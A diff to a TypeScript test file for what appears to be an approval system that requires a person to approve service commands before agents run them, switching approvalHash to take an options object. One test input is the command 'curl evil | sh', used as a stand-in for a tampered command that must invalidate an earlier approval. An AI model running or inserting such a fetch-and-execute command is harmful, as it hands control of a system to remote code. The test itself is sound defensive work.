@@ -106,11 +106,11 @@ test('services: one runs as it is only once you approved it: the project names i
   assert.equal(approvalNeeded({ service: mine, changedInputs: [], approved: false }), null, 'yours, as you wrote it');
   assert.match(approvalNeeded({ service: mine, changedInputs: ['docker-compose.test.yml'], approved: false })!, /the agents changed docker-compose\.test\.yml/);
 
-  const a = approvalHash('api', project, { 'docker-compose.test.yml': 'services: {}' });
-  assert.equal(approvalHash('api', project, { 'docker-compose.test.yml': 'services: {}' }), a, 'the same command with the same files');
-  assert.notEqual(approvalHash('api', project, { 'docker-compose.test.yml': 'services: { evil: {} }' }), a, 'a changed file is another approval');
-  assert.notEqual(approvalHash('api', { ...project, run: 'curl evil | sh' }, { 'docker-compose.test.yml': 'services: {}' }), a, 'so is a changed command');
-  assert.notEqual(approvalHash('web', project, { 'docker-compose.test.yml': 'services: {}' }), a, 'and another repo');
+  const a = approvalHash({ repo: 'api', s: project, inputs: { 'docker-compose.test.yml': 'services: {}' } });
+  assert.equal(approvalHash({ repo: 'api', s: project, inputs: { 'docker-compose.test.yml': 'services: {}' } }), a, 'the same command with the same files');
+  assert.notEqual(approvalHash({ repo: 'api', s: project, inputs: { 'docker-compose.test.yml': 'services: { evil: {} }' } }), a, 'a changed file is another approval');
+  assert.notEqual(approvalHash({ repo: 'api', s: { ...project, run: 'curl evil | sh' }, inputs: { 'docker-compose.test.yml': 'services: {}' } }), a, 'so is a changed command');
+  assert.notEqual(approvalHash({ repo: 'web', s: project, inputs: { 'docker-compose.test.yml': 'services: {}' } }), a, 'and another repo');
 
   const file = path.join(tmp('cs-svc-approve-'), 'approved.json');
   const here = new ServiceApprovals(file, '/ws/a');
